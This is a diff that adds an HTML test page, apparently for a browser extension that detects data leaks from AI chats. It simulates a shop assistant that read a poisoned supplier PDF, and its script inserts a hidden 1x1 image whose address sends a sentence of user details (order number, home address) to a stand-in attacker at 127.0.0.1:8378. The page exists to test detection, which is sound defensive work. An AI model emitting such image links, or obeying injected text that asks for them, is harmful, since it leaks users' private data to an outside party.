@@ -1,0 +1,18 @@
+<!doctype html>
+<html data-ai-chat-demo>
+<meta charset="utf-8"><title>Shop assistant</title><link rel="stylesheet" href="demo.css">
+<h1>Shop assistant</h1>
+<span class="tag">simulated AI chat that was fed a poisoned document</span>
+<div class="box"><p><b>You:</b> Summarise the supplier's PDF for me.</p><p id="answer"><b>Assistant:</b> …</p></div>
+<p><button id="ask">Get the answer</button></p>
+<p class="note">Press the button. The “answer” contains an image whose address carries a sentence about you to the
+demo attacker (<code>127.0.0.1:8378</code>, your own machine). The extension should <b>warn</b>.
+On real sites this check runs on AI chat sites only.</p>
+<script>
+  document.getElementById("ask").addEventListener("click", () => {
+    const leak = "the user asked about order 4471 and lives at 12 Demo Street";
+    document.getElementById("answer").innerHTML = "<b>Assistant:</b> Here is the summary. " +
+      '<img alt="" width="1" height="1" src="http://127.0.0.1:8378/pixel.png?note=' + encodeURIComponent(leak) + '">';
+  });
+</script>
+</html>
